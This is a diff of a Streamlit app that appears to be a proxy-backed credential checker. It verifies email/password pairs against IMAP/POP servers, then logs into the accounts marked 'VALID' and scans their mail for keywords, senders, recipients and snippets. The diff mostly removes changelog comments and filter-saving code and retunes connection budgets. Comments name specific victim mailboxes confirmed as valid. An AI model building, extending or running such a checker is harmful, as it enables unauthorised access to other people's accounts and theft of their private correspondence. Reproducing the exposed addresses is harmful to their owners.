@@ -17764,47 +17764,12 @@ def _kw_pool_get(pending=0):
 
 # @@SUB 087.5 KW_SCAN_SETTLE
 def kw_pending(scope=None) -> int:
-    """Outstanding scans for this scope. The live figure the panel prints.
-
-    v13.86 FIX KW-POOL-2: clamped at zero on the read as well as the write. The
-    counter is now the truth - the settle no longer zeroes it - so a stray extra
-    decrement could otherwise print a negative queue.
-    """
+    """Outstanding scans for this scope. The live figure the panel prints."""
     with _kw_lock:
         return max(0, int((_KW_ST.get(scope or _kw_scope()) or {}).get("inflight", 0)))
 
 def kw_scan_settle(scope=None, left_n=None) -> int:
-    """Mark this scope settled and RECORD what is still outstanding. Script thread only.
-
-    v13.86 FIX KW-COUNT-2: called by block 106's finally AFTER kw_drain() has
-    flushed the final results into the buckets. Only the settled flag used to be
-    raised, so kw_pending() kept its last non-zero value for ever and the summary
-    went on reading "1 queued" over a run that had already stopped.
-
-    v13.86 FIX KW-COUNT-3: AND THE FIGURE IT PUBLISHES IS THE CALLER'S. The old
-    version derived kw_scan_left from len(_kw_done), but the drain that runs
-    immediately before it has already emptied that deque - so the leftover was
-    always 0.
-
-    v13.86 FIX KW-COUNT-4: AND `left_n` IS ACTUALLY A PARAMETER. The edit used
-    the name in the body without adding it to the signature, so the write raised
-    NameError, the swallow-all except ate it, and kw_scan_left was never set by
-    this function at all.
-
-    v13.86 FIX KW-POOL-2: AND IT NO LONGER ZEROES THE COUNTER. KW-COUNT-2 zeroed
-    inflight here to stop the stale figure, but that is also what made the
-    outstanding count unreadable: the queue outlives the run by design (the
-    workers keep scanning, block 105 drains them on every load), so zeroing threw
-    away the one number that says how much is still coming, and _kw_hits_html
-    then forced the figure to 0 as well. The counter is left alone now and
-    decrements itself as the leftovers finish, so the panel shows the real
-    outstanding figure - "still being read" - and it disappears when the queue
-    really is empty. kw_scan_left keeps the settled-time figure for the note and
-    for the empty guard.
-
-    Nothing can be lost by not zeroing: workers decrement with max(0, ...), the
-    done deque is untouched, and a later drain still collects every leftover.
-    """
+    """Mark this scope settled and RECORD what is still outstanding."""
     _scope = scope or _kw_scope()
     with _kw_lock:
         _st = _KW_ST.get(_scope)
@@ -17818,114 +17783,6 @@ def kw_scan_settle(scope=None, left_n=None) -> int:
     except Exception:
         pass
     return 0
-
-# ---------------------------------------------------------------------------
-# v13.86 FIX KW-FILTER-6: THE PICKS SURVIVE A RELOAD.
-#
-# The account and keyword selections were session_state only, and a browser
-# refresh is a NEW session - so the selectors came back empty every time and the
-# narrowing had to be redone by hand after every reload, which is exactly what
-# the panel's own restore already prevents for the hits themselves.
-#
-# They are mirrored into this user's own kw_filter_state.json, on the same
-# per-user prefix as every other keyword leftover, and re-seeded on load. Three
-# properties are deliberate:
-#
-#   * the SEED is here, at the end of this sub, and not beside the other seeds
-#     higher up - the owner gate in this block POPS these two keys when the
-#     unlocked user changes, so a seed placed above it would be thrown away on
-#     exactly the load where it matters. This sub runs after the pop and before
-#     block 105 builds the widgets, which is the only window where assigning the
-#     keys is both legal and durable.
-#   * the WRITE is on the widgets (on_change), on the four Select all / Clear
-#     buttons (on_click) and on the prune, so every path that changes a pick
-#     records it. A pick the new row set no longer offers is pruned and the
-#     pruned result is saved, so the file cannot fill with dead names.
-#   * the READ is guarded and capped. A missing, half-written or hand-edited file
-#     can only cost picks, never raise - and a pick that is not in the current
-#     option list is dropped by the prune before Streamlit validates it.
-#
-# Nothing here can reach another user: the path goes through user_file().
-# ---------------------------------------------------------------------------
-KW_FILTER_STATE_NAME = "kw_filter_state.json"
-KW_FILTER_SAVE_MAX = 400
-
-def _kw_filter_state_path():
-    try:
-        return user_file(KW_FILTER_STATE_NAME)
-    except Exception:
-        return KW_FILTER_STATE_NAME
-
-def _kw_filter_state_load():
-    """This user's saved picks. Never raises, always both lists."""
-    out = {"accounts": [], "keywords": []}
-    path = _kw_filter_state_path()
-    try:
-        if not os.path.exists(path):
-            return out
-        with open(path, encoding="utf-8") as _fh:
-            _data = json.load(_fh)
-        if isinstance(_data, dict):
-            out["accounts"] = [str(_x) for _x in
-                               (_data.get("accounts") or [])][:KW_FILTER_SAVE_MAX]
-            out["keywords"] = [str(_x) for _x in
-                               (_data.get("keywords") or [])][:KW_FILTER_SAVE_MAX]
-    except Exception:
-        return {"accounts": [], "keywords": []}
-    return out
-
-def _kw_filter_state_save(accounts=None, keywords=None):
-    """Merge one or both lists into this user's file and write it atomically."""
-    cur = _kw_filter_state_load()
-    if accounts is not None:
-        cur["accounts"] = [str(_x) for _x in accounts][:KW_FILTER_SAVE_MAX]
-    if keywords is not None:
-        cur["keywords"] = [str(_x) for _x in keywords][:KW_FILTER_SAVE_MAX]
-    path = _kw_filter_state_path()
-    tmp = path + ".tmp"
-    try:
-        with file_write_lock:
-            with open(tmp, "w", encoding="utf-8") as _fh:
-                json.dump(cur, _fh, indent=1)
-            os.replace(tmp, path)
-    except Exception as _e:
-        warnings.warn(f"could not save {KW_FILTER_STATE_NAME}: {_e}")
-    return cur
-
-def _kw_filter_save():
-    """The two multiselects moved: remember BOTH picks for this user."""
-    try:
-        _kw_filter_state_save(
-            accounts=list(str_lit.session_state.get("kw_filter_accounts") or []),
-            keywords=list(str_lit.session_state.get("kw_filter_keywords") or []))
-    except Exception:
-        pass
-
-def _kw_filter_set(which, values):
-    """A Select all / Clear button: assign the key AND persist it.
-
-    The callback runs before the widgets are instantiated on the rerun, so the
-    assignment is legal; the save is what makes it survive the reload that
-    follows. `which` is "accounts" or "keywords" and matches the keyword
-    argument of _kw_filter_state_save().
-    """
-    key = ("kw_filter_accounts" if which == "accounts"
-           else "kw_filter_keywords")
-    vals = [str(_x) for _x in (values or [])]
-    try:
-        str_lit.session_state[key] = vals
-    except Exception:
-        pass
-    _kw_filter_state_save(**{which: vals})
-
-# The seed. Below the owner gate (which pops these keys) and above block 105
-# (which builds the widgets), never passed as a `value=` so Streamlit takes the
-# session copy without a duplicate-default warning.
-_kw_filter_saved = _kw_filter_state_load()
-if "kw_filter_accounts" not in str_lit.session_state:
-    str_lit.session_state["kw_filter_accounts"] = list(_kw_filter_saved["accounts"])
-if "kw_filter_keywords" not in str_lit.session_state:
-    str_lit.session_state["kw_filter_keywords"] = list(_kw_filter_saved["keywords"])
 # @@ENDSUB 087.5
 
 def _kw_scan_window() -> int:
@@ -25527,11 +25384,6 @@ def _check_account_core(email, password, conf, domain, proxy_pool, thread_state,
 section_title("🚀", "Execute Live Checking Engine",
               "proxy-backed, post-auth verified, resumable")
 
-# v13.80 WAVE 8: THE SWEEP LIVES HERE because this block is module level and runs
-# on EVERY load of the app - which is exactly the cadence a "did it deliver"
-# watchdog needs. Anything armed by the last load and not satisfied by the time
-# this one starts is reported to the bell as kind="watch". It fires once per
-# window, so a rerun loop cannot turn one dead fetch into fifty notifications.
 try:
     import sentinel as _sentinel
 except Exception:
@@ -25539,19 +25391,6 @@ except Exception:
 if _sentinel is not None:
     _sentinel.sweep()
 
-# v13.81 WAVE 13: THE LAST-RESORT CLASSIFIER IS CONFIGURED HERE, once, from the
-# GEMINI_* keys block 043 bridged into os.environ. This block is module level and
-# runs on every load, which is the only cadence a configure() has - block 067
-# calls classify() from worker threads long after any script run has ended.
-#
-# The drain is a DAEMON THREAD and runs once per session: block 067 has already
-# queued whatever it could not place, the account that produced it is long gone,
-# and the next account that sees the same text gets the cached token. Nothing
-# here can block the script thread, the ladder or a verdict.
-#
-# `_AI` is the same module object block 067 imported. Re-binding the name to the
-# same object (or to None on the same failure) is harmless because 067 looks the
-# global up at call time.
 try:
     import aiassist as _AI
 except Exception:
@@ -25570,16 +25409,9 @@ if _AI is not None:
 
 RESULT_ACTION_MODES = BUCKETS
 
-# v13.86 FIX CS-2: the sent Credentials Sorter section is ONE extra option, and
-# only while something is actually sent. _cs_label() rebuilds it from the keys
-# every run, so a bucket a new run emptied cannot leave a dead label behind.
 ACTION_OPTIONS = (list(PREFILTER_LABELS) + [label for label, _ in BUCKETS]
                   + ([_cs_label()] if _cs_label() else []))
 
-# v13.71: THE SELECTOR SITS BETWEEN THE HEADING AND THE BUTTONS. It used to be
-# squeezed into a 0.35 column beside Start/Stop, so on a phone the thing that
-# decides WHICH queue runs was the smallest control on the page. It is now read
-# before the button that acts on it.
 _seed_widget("bb_action_mode", choices=ACTION_OPTIONS, dflt=ACTION_OPTIONS[0])
 engine_action_mode = str_lit.selectbox(
     "Engine Action Mode:", options=ACTION_OPTIONS,
@@ -25589,8 +25421,6 @@ engine_action_mode = str_lit.selectbox(
          "Sorter appears here as ONE entry and runs exactly the accounts you sent."
 )
 if engine_action_mode == "Resume Unfinished":
-    # runstate.summary() reads the watchdog record, so this is the truth about
-    # whether anything is actually resumable - not a glob that always matched.
     _rs_lines = runstate.summary()
     if _rs_lines:
         for _rs_line in _rs_lines:
@@ -25607,8 +25437,6 @@ with col_action1:
              "reason on the run record FIRST, then reruns, so the next page load "
              "reports 'Stopped by user' and leaves the queue resumable.")
 with col_action2:
-    # v13.71: batch state, read straight from session_state so no Apply Settings is
-    # needed. It is published as text only - the engine never reads it.
     _batch_on = bool(str_lit.session_state.get("bb_batch_on"))
     try:
         _batch_size = max(0, int(str_lit.session_state.get("bb_batch_size") or 0))
@@ -25621,9 +25449,6 @@ with col_action2:
     else:
         str_lit.caption("Batch off")
 
-# v13.81: THE CAPS ARE VISIBLE. A budget nobody can see is a budget nobody
-# believes, and the failure mode of an unbounded classifier is a silent quota
-# bill. Read from report(), which never raises.
 if _AI is not None:
     try:
         _ai_rep = _AI.report()
@@ -25639,376 +25464,35 @@ if _AI is not None:
     else:
         str_lit.caption("🤖 Unknown-tail classifier: off (GEMINI_ENABLED or key absent).")
 
-# v13.86 FIX KW-1: _kw_live IS NOT CREATED HERE ANY MORE. Block 087 already made
-# the slot, under the keyword controls, before this block ran - a second
-# str_lit.empty() here would append a SECOND element further down the page and
-# leave the first one blank for ever. This block only defines the function and
-# gives it its first paint.
-#
-# v13.86 FIX KW-2: AND THE PANEL NOW HAS A TARGET BESIDE THE TABS. _kw_live sits
-# under the keyword controls, hundreds of lines above the run tabs, so during a
-# run the hits were painted off-screen and after the run the tabs no longer
-# existed to paint into. The third tab below creates two elements of its own and
-# _kw_panel holds them; it is a MODULE value, so it resets every script run and
-# render_kw_panel() falls back to _kw_live whenever the tabs are not on screen.
-# Block 106 already calls render_kw_panel() after every scan, so the panel
-# repaints on the scan's own event and nothing else has to know it exists.
-#
-# v13.86 FIX KW-PANEL-2: THE CAP AND THE GATE.
-# * _KW_ROW_CAP was 60 and the renderer sliced the list to it, so a run with
-#   more than 60 hits hid everything past the sixtieth behind a "N more" line -
-#   the panel appeared to stop, and the oldest rows were the ones lost. It is
-#   0 now, meaning NO CAP: every row is drawn, inside the scroller. The name is
-#   kept so the intent stays readable.
-# * render_kw_panel() returns immediately while the gate in block 087 is off,
-#   so the panel is genuinely hidden instead of being painted off-screen.
-#
-# v13.86 FIX KW-PANEL-3: THE TRACE STOOD IN FOR THE PANEL, AND A RELOAD EMPTIED
-# IT. The function had exactly ONE guard - "no counts, no rows, no trace" - so
-# any state holding a trace and no rows fell straight through to the trace and
-# drew nothing else: the panel read as a log. After a reload it was worse, because
-# the rehydrate restores the BUCKET and not the count table, so counts and rows
-# were both empty and the panel drew NOTHING AT ALL - not even the hit count.
-# There are three states now, they are mutually exclusive, and the trace can no
-# longer stand in for hits. _kw_rehydrate_here() is the panel's own last resort
-# and refills both the bucket and the counts from the newest file.
-#
-# v13.86 FIX KW-PANEL-5: THE ROWS WENT TO THE WRONG SURFACE, AND THE TRACE WENT
-# TO ONE SURFACE ONLY. `draw_into = tab_hits if tab_hits is not None else live`
-# meant that DURING A RUN the tab dict was populated, so every hit row was
-# painted into the third run tab and the panel under the keyword controls got
-# nothing but the summary line - which is the reported symptom, hits missing
-# while the trace showed. The trace had the mirror-image fault: it was drawn
-# unconditionally and only into `tab_trace`, so it could never be switched off
-# and never appeared under the controls. The trace is also an HTML block rather
-# than st.code, so it no longer greys out while the run works.
-#
-# v13.86 FIX KW-PANEL-6: THE PANEL CRASHED THE PAGE. The trace block was built by
-# concatenating ten literals and then applying ONE % operator to the result - and
-# the CSS inside it contains "max-width:100%;", so the % in "100%" started a
-# format spec and the very next character, ";", was rejected:
-# ValueError: unsupported format character ';' (0x3b) at index 77
-# render_kw_panel() is called at MODULE level (the first paint just below, and
-# again after every scan from block 106), so that single line took the whole page
-# render down and the hits, the counts and the summary all vanished behind the red
-# box. The hit block had the same class of bug waiting for it. Both are built by
-# PLAIN CONCATENATION now - no % operator ever touches a CSS string - and the two
-# builders are named functions so neither can regress into a formatted literal.
-#
-# v13.86 FIX KW-PANEL-7: THE HIT BUILDER STILL HAD THE BUG IN A SECOND FORM. Its
-# two style strings were built ONCE, above the generator, from `lbl` and `val` -
-# names that only exist INSIDE the generator - so the first hit raised
-# NameError: name 'lbl' is not defined
-# and, because this function runs from a MODULE-level call, the whole page died
-# with it. They are built per pair by a local _cell() now, so the names are bound
-# where they are read and the two CSS strings are never reused across rows.
-#
-# v13.86 FIX KW-UNSCANNED-2: THE PANEL COUNTS THREE WAYS. The summary line used to
-# say "N hit message(s)" and nothing else, so an account that never opened was
-# invisible. It now carries hit / scanned-clean / unscanned side by side, and an
-# amber strip lists the unscanned accounts with a "Re-scan these" button that
-# re-queues exactly them through kw_scan_resubmit() - no re-check, no new verdict.
-# The strip is drawn above the rows and only while something is unscanned.
-# _kw_note_outcome() (block 087) maintains the list on the script thread, so a
-# re-scanned account drops off it the moment it finally opens.
-#
-# v13.86 FIX KW-PANEL-8: THE LABEL PRINTED THREE TIMES. KW-PANEL-5 fixed WHICH
-# surfaces were legal and then painted EVERY legal surface on EVERY call - the
-# whole hit block (summary line, unscanned strip, keyword table, every row) went
-# into _kw_live AND _kw_panel["head"] AND ["hits"] AND ["trace"]. On a phone that
-# reads as the panel repeated three times, stacked, with the third copy sitting
-# where the scan log should be. It is TWO elements now - one head, one trace - and
-# the renderer picks exactly ONE surface per group: the tab while a run is on
-# screen, the slot under the controls otherwise. Never both, so nothing repeats.
-#
-# v13.86 FIX KW-LIVE-1: AND THE PANEL SURVIVES A RELOAD. kw_trace was
-# session_state only and was written to disk NOWHERE, so a refresh - or a
-# backgrounded phone tab being reaped - deleted the whole scan log with no restore
-# path at all; and the hits only ever came back through _kw_rehydrate_hits(),
-# which needs a kw_hits_*.txt that block 107 does not write until the run has
-# ENDED, so a reload mid-run lost those too. The live panel state (hit lines,
-# counts and trace) is mirrored into this user's own kw_live_state.json on every
-# paint, throttled, and read back when the session is empty. Everything goes
-# through user_file(), so one user can never restore another's hits.
-#
-# v13.86 FIX KW-LIVE-2: THE THROTTLE WAS DEFEATED AND THE TRACE COULD NOT COME
-# BACK ALONE. The one-second gate read a MODULE dict, which is rebuilt at 0.0 on
-# every script run - so `now - 0.0` cleared it every time and every paint
-# rewrote the whole mirror, up to 2000 lines plus the trace, under the write
-# lock. The stamp is per session now, so the gate actually holds; the module
-# dict is only a fallback for a session that refuses the write. The restore also
-# used to give up when the hit list was empty, which threw away a trace that had
-# been written before the first hit landed - it restores either list now.
-#
-# v13.86 FIX KW-LIVE-3: THE RELOAD BROUGHT THE ROWS BACK AND NOTHING ELSE. Block
-# 087's _kw_rehydrate_hits() runs at load and refills the ROW LIST before the
-# first paint ever happens, so the "nothing here" guard was already false and the
-# mirror was never read: the counts table, the scanned-clean figure, the unscanned
-# strip and the whole trace stayed gone, and the summary fell back to summing the
-# rows it had (26 hits/34 occurrences read back as 25/32). Three changes end it:
-# * the four counters and the unscanned list go INTO the mirror;
-# * the restore fills each field only where the session is missing it, instead
-#   of giving up when any one list is present;
-# * the restore runs on a FRESH SESSION only. A rerun keeps session_state, so a
-#   rerun must not restore over live data - and must not resurrect a panel the
-#   user just cleared. `_kw_painted` is that marker: absent on a reload, set by
-#   the first paint, so the mirror is read once per fresh session and never on
-#   a rerun.
-#
-# v13.86 FIX KW-LIVE-4: THE MIRROR NOW CARRIES THE ROWS THEMSELVES, HEADERS
-# INCLUDED, AND THE COUNT STOPS EATING ONE. KW-LIVE-3 restored the counts and the
-# trace but not the rows, so the row list still came back from the bucket file -
-# and a bucket line is a hit_line() string, which never contained From or To. That
-# is why every restored row read "(not captured by the run path)" on a message
-# whose sender was on screen a moment earlier, and why the total fell 26/34 ->
-# 25/32: _kw_rows() keyed on account+folder+subject, so two hits sharing those
-# three collapsed into one. Two changes:
-# * a SLIM copy of each detail row - account, folder, date, matched-in, subject,
-#   From, To, keyword counts and the already-computed snippet, NO bodies - goes
-#   into the mirror, and the restore puts it back into kw_hits_detail. The panel
-#   then renders real rows again, headers and all, and a restored snippet is not
-#   overwritten by the empty body a restored row carries.
-# * the dedupe key is account+folder+DATE+subject[:90]. Date separates two mails
-#   that share a subject, and the 90 is the same cut hit_line() makes, so the
-#   detail row and its own bucket line still collide exactly as they should and
-#   nothing doubles.
-#
-# v13.86 FIX KW-SCAN-TAIL-1: THE SCANS OUTLIVE THE RUN, AND NOTHING COLLECTED THEM.
-# kw_scan_submit() only refuses at KW_SCAN_QUEUE_MAX in flight, so every VALID
-# account is accepted; but the pool is a handful of workers and one scan takes
-# 13-30s, so a two-minute run finishes with the queue still full. kw_drain() was
-# called on the run thread per account and once more in block 106's finally -
-# then never again. _kw_pool is a MODULE pool that is never shut down, so the
-# workers kept scanning, appended each finished result to _kw_done[scope], and
-# nothing ever called _kw_apply on them. A run scanned 15 accounts and discarded
-# the rest of the work. This block now drains on EVERY load while no run is
-# active, which is the only cadence left after the loop is gone: a reload
-# collects everything that landed. The in-flight count is drawn in the summary so
-# the outstanding scans are visible while they run instead of silent.
-#
-# v13.86 FIX KW-SKIP-1: AND THE SKIP LIST IS COUNTED. kw_skipped_n is the number
-# of mails the skip list removed this run. It is mirrored, restored and reset
-# with the run exactly like the other counters, and it is drawn in the summary so
-# the list's work is visible rather than invisible. A skipped mail is not a hit
-# and it is not clean - it is its own figure.
-#
-# v13.86 FIX KW-PANEL-10: THE RE-SCAN BUTTON IS PART OF THE PANEL NOW. It used to
-# be drawn in this block, which runs BEFORE the run loop - so at paint time
-# kw_unscanned_n was still 0, the button did not exist during the run, and it only
-# appeared on the next page load, which is why it showed up on a refresh and
-# nowhere else. It is painted by render_kw_panel() instead, which block 106 calls
-# after every drain, so it appears the moment the first account is unscanned and
-# disappears when the last one opens. It has its own slot (_kw_panel["rescan"],
-# falling back to _kw_live_rescan) so it can never overwrite the hits.
-#
-# v13.86 FIX KW-13: A RELOAD REBUILT NOTHING. A refresh never sets
-# start_engine_btn, and block 106 is the body of the try INSIDE the branch below,
-# so on a reload neither the tabs nor their slots were ever created - the Live
-# Trace tab and the report tab simply vanished. The arm is `if not
-# start_engine_btn:` and it sits immediately BEFORE the branch, which makes it
-# mutually exclusive with a press without needing to know where the branch
-# closes (it does not close until well past block 106). It rebuilds the two tabs
-# from what is already restored and starts nothing - no pool work, no executor,
-# no verdict.
-#
-# v13.86 FIX KW-BTNKEY-1: THE RE-SCAN BUTTON HAD NO KEY, AND KEYING IT ALONE WOULD
-# NOT HAVE BEEN ENOUGH. render_kw_panel() is called at MODULE level and again from
-# block 106 after EVERY drain, so the button was constructed many times inside one
-# script run and every construction minted another auto-id - the fatal
-# StreamlitDuplicateElementId at the button line, which took the whole page down
-# the moment anything was unscanned. The button carries a fixed key per surface
-# now (kw_btn_rescan in the tab slot, kw_btn_rescan_live under the controls), and
-# _KW_BTN_PAINTED makes it paint ONCE per surface per run, so the container holds
-# one button however often the panel repaints.
-#
-# v13.86 FIX KW-COUNT-1: AND "STILL SCANNING" STOPS OUTLIVING THE RUN. The cyan
-# in-flight figure was drawn whenever kw_pending() was non-zero, so the moment
-# block 106's finally printed "Check Complete" the line above it still read
-# "3 still scanning" - the drain had not been allowed to settle first. Block 106
-# drains, then sets kw_scan_settled and repaints; this block shows "still
-# scanning" only while the run is live and "queued" once it is settled, and the
-# footer note says which of the two it is.
-#
-# v13.86 FIX KW-PLAIN-1: THE SCAN LADDER HAD NO PLAINTEXT RUNG, AND THAT IS WHY
-# ACCOUNTS SAT UNSCANNED FOR EVER. Block 087's _kw_imap_open() builds exactly two
-# kinds of attempt - SSL on 993 and STARTTLS on 143 - and _kw_pop_open() only ever
-# tries SSL on 995. A cPanel/Plesk provider that answers "TLS not supported by
-# server" on 143 and refuses 993 outright is therefore UNREACHABLE by the scan,
-# even though the verifier opened the very same mailbox a moment earlier on 143
-# PLAIN and returned VALID. The CSV shows it: zi569148@jiujiuwy.com was verified
-# VALID on imap.jiujiuwy.com:143 PLAIN, and its scan then walked 993 direct, 993
-# proxy, 143 direct abort, 143 proxy abort, POP, and gave up with
-# "could not be opened over IMAP or POP3". Because the ladder is what failed, a
-# re-scan re-ran the same ladder and failed identically - which is the whole of
-# the "Re-scan does nothing" report. Two rungs are added here, IMAP PLAIN 143 and
-# POP3 STARTTLS/PLAIN 110, on their own small budget, and 087 is left untouched:
-# this block runs before any scan can be submitted, so the names it rebinds are
-# the ones _kw_scan_pure() will resolve.
-#
-# v13.86 FIX KW-PROVEN-1: AND THE SCAN USES THE ENDPOINT THE VERDICT PROVED. The
-# scan re-derived hosts from get_servers() and started at the top of the ladder
-# every time, so the winning host:port:transport the verification had just used
-# was thrown away and paid for again - up to 96s of dead timeouts per account
-# (KW_CONNECT_TIMEOUT 8 x 3 hosts x 2 modes x 2 transports) behind a three-worker
-# pool, which is the slowness. Block 106 records the winning endpoint from the
-# verdict detail into kw_proven; the opener tries exactly that, once, # before anything else. KW_CONNECT_TIMEOUT is 10, kept for stubborn mailboxes,
-# because the rungs that are left are the genuinely dead ones.
-#
-# ==========================================================================
-# v13.86 FIX KW-OPEN-2 / KW-OPEN-3 / KW-OPEN-4 / KW-OPEN-5 / KW-OPEN-6
-#
-# THE TRACE THAT STARTED THIS, on an account the CHECKER had opened in two
-# seconds (mstasch@gci.net, VALID, imap.gci.net:143, proxy):
-#
-#   143 proven direct r1 TimeoutError / proven proxy r1 x2
-#   143 proven direct r2 TimeoutError / proven proxy r2 x2
-#   993 direct / proxy / proxy      mail.gci.net:993 direct / proxy / proxy
-#   open budget spent - giving up on IMAP
-#   143 plain direct / proxy        plaintext budget spent - giving up on IMAP
-#   POP3 995 direct / proxy / proxy / direct      open budget spent
-#   110 plain / PortBlocked / PortBlocked          pop3.gci.net:110 plain Timeout
-#   plaintext budget spent - giving up on POP3     ERR connect -> unscanned
-#
-# About 35 dials and 175 seconds on connect, ZERO folders read, on an account
-# that another part of the same app opened in two seconds. Five separate faults,
-# and every one of them is fixed in the two openers below.
-#
-# KW-OPEN-2  THE FIXED TWO-ROUND LOOP. `for _round in (1, 2)` over every
-#            transport meant the SAME host:port was dialled up to six times -
-#            direct, proxy, proxy, then all three again - before the ladder moved
-#            at all, and every proxy dial is ~12s on a slow host. One round now:
-#            direct then ONE proxy per rung. The second round survives only as a
-#            two-dial retry of the SINGLE best rung, and only when that rung
-#            timed out and nothing else answered.
-#
-# KW-OPEN-3  THE ENDPOINT THAT WORKED WAS NEVER RE-USED. Every other gci.net
-#            account logged in on imap.gci.net:143 or mail.gci.net:143; for
-#            mstasch 143 timed out once, the ladder walked off to 993 and
-#            mail.gci.net, then abandoned IMAP - and never came back to 143,
-#            the one that answers. Rungs are built ONCE into an ordered,
-#            DEDUPED list keyed host|port, with the proven endpoint and the
-#            cached endpoint at the head, so nothing is dialled twice and the
-#            proven port keeps its proven mode instead of being re-tried as a
-#            different one.
-#
-# KW-OPEN-4  NO DOMAIN MEMORY. Eight gci.net accounts ran; six scanned and two
-#            did not, and the working endpoint was known inside that run and
-#            shared with nobody. kw_endpoint_cache in _user_state() is
-#            (domain) -> (host, port, mode, proto, ts), per user, 30-minute TTL,
-#            capped, refreshed on every success. The FIRST account on a domain
-#            pays the ladder; every later account on it goes straight to the
-#            endpoint that already logged in.
-#
-# KW-OPEN-5  PROTOCOL FALLBACK RAN AFTER THE BUDGET WAS ALREADY GONE. IMAP was
-#            burned to zero, then POP3 started with nothing left, then plaintext
-#            with nothing left - and each phase printed "budget spent" only
-#            after it had spent it. Each opener now holds a HARD WALL of its own
-#            (_KW_OPEN_BUDGET), the open phase is capped at _KW_OPEN_DIALS, and
-#            the plaintext tail is reserved by _KW_PLAIN_FLOOR so it always gets
-#            a real turn instead of inheriting an empty one. The POP3 opener is
-#            a separate call with its own wall, so IMAP can no longer starve it.
-#
-# KW-OPEN-6  ProxyPortBlocked ON 110 WAS DIALLED TWICE PER HOST, though a 403 on
-#            a blocked port cannot change - the checker's "advance, don't
-#            rotate" rule was not in the scanner. A port-blocked proxy is
-#            dropped for THAT PORT only and the next rung is dialled at once.
-# ==========================================================================
-#
-# v13.86 FIX KW-EMPTY-3: AND THE FIVE CARDS BECOME FOUR. "Scanned clean" and
-# "Scanned, empty mailbox" were two cards that both meant the same thing to a
-# reader - no hit in this mailbox - and the empty card was usually 0 while the
-# clean figure had to be printed minus it to stay honest. They are one card now,
-# "Account scanned no hit found in the mailbox", carrying kw_cleared_n (which
-# already counts both), and the summary line drops its empty segment for the
-# same reason. The per-account trace still says which of the two it was, so
-# nothing is lost. kw_empty_n survives as the internal counter and still feeds
-# the paint guards, so a run whose only outcome is empty mailboxes still paints
-# its cards instead of falling through to the "no keyword scan yet" caption.
 _kw_panel = {"head": None, "trace": None, "rescan": None}
-
-# KW-BTNKEY-1: which surfaces have already been given their Re-scan button this
-# run. Module level, so it resets with every script run - which is exactly the
-# lifetime a duplicate widget id has.
 _KW_BTN_PAINTED = set()
-
-# KW-FILTER-3: the filter widgets are constructed ONCE per script run, in their
-# own slot. The set is module level for that reason and nothing displays it.
 _KW_FILTER_PAINTED = set()
-
-# KW-PAINT-1: 200, not 0. The scroller still holds everything the bucket has, but
-# a 900-hit run no longer pushes 900 html blocks at the browser on every paint.
-# KW-PAINT-4: 120. The footer says how many of how many and the bucket carries the
-# rest; 120 rows is already more than a phone can read between two paints.
 _KW_ROW_CAP = 120
-
-# KW-PAINT-4: how many bucket lines _kw_rows() may parse per paint.
-# KW-COUNT-3: 900 -> 300. The headline total is read from the bucket now, so the
-# parse no longer has to reach the whole list - it only has to reach further than
-# _KW_ROW_CAP draws. A third of the splits per paint, on the script thread.
 _KW_ROW_PARSE_MAX = 300
-
-# KW-PAINT-1: the same for the trace block. 0 was "draw every line"; the export
-# still carries the whole log, and 200 lines is more than a phone can read.
 _KW_TRACE_CAP = 200
-
-# KW-PAINT-2/3: KW_COPY_MAX is NOT defined here. The export renderer that reads
-# it is called from block 087 sub 087.2, which runs before this block, so the
-# constant lives there. A definition here would be a second assignment of a name
-# this block never reads.
-
-# KW-FILTER-3: how many options each selector may offer.
 KW_FILTER_ACCT_CAP = 400
 KW_FILTER_KW_CAP = 60
-
-# KW-ACCT-1: how many keywords an account label may show before it elides.
 KW_ACCT_LABEL_KWS = 5
-
-_KW_SNIP = 170            # characters of body shown around a hit
-
-# v13.86 FIX KW-LIVE-5: keyed by cache owner, not one shared string. A module dict
-# is process-wide, so a second session in the same process saw the first user's
-# stamp, believed the file had already been healed and skipped the count rebuild.
+_KW_SNIP = 170
 _KW_HEALED = {}
-
-# KW-PLAIN-1: 10, kept deliberately for a stubborn mailbox. Every rung that is
-# left is a genuinely dead one, so the timeout is what decides the cost of a dead
-# rung - the open budget and the dial caps below are the brakes instead of it.
 KW_CONNECT_TIMEOUT = 10
-# KW-PLAIN-2: a FLOOR on the plaintext tail's wall (see the openers), not a share
-# of the head's - the tail always gets a real turn and still cannot run away.
 _KW_PLAIN_BUDGET = 12.0
-_KW_PROVEN_MAX = 2000        # proven endpoints kept, oldest dropped
-_KW_RESCAN_MAX = 180.0       # how long a re-scan may drive the panel
-
-# ---- KW-OPEN-2..6: the ladder's own budget and its domain memory ------------
-# A WALL, not a share: one opener may not run longer than this whatever the
-# phases do, and the plaintext tail is reserved out of it by _KW_PLAIN_FLOOR so
-# it can never be entered with nothing left. The dial caps are the second brake,
-# for a host that answers instantly with a refusal and would otherwise let the
-# clock alone decide how many rungs fit.
-_KW_OPEN_BUDGET = 60.0
+_KW_PROVEN_MAX = 2000
+_KW_RESCAN_MAX = 180.0
+_KW_OPEN_BUDGET = 75.0
 _KW_OPEN_DIALS = 12
 _KW_OPEN_RETRY_DIALS = 2
 _KW_PLAIN_DIALS = 6
-_KW_PLAIN_FLOOR = 7.0
-_KW_RETRY_FLOOR = 14.0       # the one best-rung retry, past the open budget
+_KW_PLAIN_FLOOR = 10.0
+_KW_RETRY_FLOOR = 16.0
 _KW_ENDPOINT_TTL = 1800.0
 _KW_ENDPOINT_MAX = 300
-
-# ---- v13.86 FIX KW-LIVE-1: the panel's own live mirror, per user ------------
 KW_LIVE_STATE_NAME = "kw_live_state.json"
 _KW_LIVE_SAVE_MAX = 2000
 _KW_LIVE_SAVE_EVERY = 1.0
 _KW_LIVE_UNSC_MAX = 200
-
-# KW-LIVE-4: rows are carried too, so a reload shows real rows with their headers.
-# They are slim (no bodies) and the snippet is computed once, at save time.
-# KW-PAINT-4: 300 -> 120, so the snippet pass per save is a third of what it was.
 _KW_LIVE_SAVE_ROWS = 120
-
-# KW-LIVE-2: a process fallback only - the real gate is the per-session stamp.
 _KW_LIVE_LAST = {"ts": 0.0}
-
 
 def _kw_live_state_path():
     try:
@@ -26016,18 +25500,7 @@ def _kw_live_state_path():
     except Exception:
         return KW_LIVE_STATE_NAME
 
-
 def _kw_live_state_load():
-    """This user's mirrored panel state. Never raises, always a dict.
-
-    v13.86 FIX KW-LIVE-4: `rows` is read as well - a slim dict per hit carrying
-    the headers and the snippet, no body. Anything that is not a dict is skipped
-    and every value is coerced, so a half-written or hand-edited file can only
-    cost rows, never raise.
-
